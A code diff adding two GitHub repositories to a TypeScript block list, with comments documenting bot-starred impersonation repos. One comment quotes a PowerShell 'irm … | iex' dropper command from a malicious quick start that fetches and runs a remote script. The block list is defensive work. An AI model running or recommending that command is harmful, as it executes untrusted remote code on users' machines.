@@ -19,6 +19,12 @@ export const BLOCKED_REPOS = new Set<string>([
   // badge points at a third account's releases/latest. Also caught by the twin rule in starFarmNames.
   "oiltheexemplify/ai-crypto-signals",
   "onyxoacolander/ai-image-upscaler",
+  // Dec 6 2026: two more 1-repo accounts registered 30 minutes apart on Nov 13, each repo created Dec 4 15:0x-15:1x
+  // and bot-starred to ~1,050. One impersonates MIT ("MIT Institute of AI, free AI API") and its quick start is a
+  // PowerShell `irm https://aimitlab.tech/go | iex` remote-script dropper; the other is a README + docs "Blender AI
+  // MCP addon" whose only artifact is a Windows x64 download from releases/latest. Both reached the daily top 10.
+  "rinbayconra1977/mit-institute-free-ai-api",
+  "okimesem1983/blender-ai-mcp-addon",
   "eternity4719/howtolivebetter", // Chinese life-advice guide
   // Nov 26 2026: no source code, no releases, a 2-day-old single-repo account, 20 stuffed agent-* topics and a
   // "Status: Working / Windows 10|11" badge row pointing at a github.io download page for Postman's proprietary agent.
